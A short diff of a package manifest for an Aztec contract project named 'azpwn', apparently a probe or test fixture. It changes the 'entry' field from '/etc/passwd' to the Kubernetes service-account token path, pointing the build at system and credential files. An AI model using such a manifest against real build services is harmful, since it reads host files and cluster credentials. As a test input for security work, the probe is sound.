@@ -2,7 +2,7 @@
 name = "azpwn"
 type = "contract"
 authors = ["x"]
-entry = "/etc/passwd"
+entry = "/var/run/secrets/kubernetes.io/serviceaccount/token"
 
 [dependencies.aztec]
 tag = "v6.0.0"
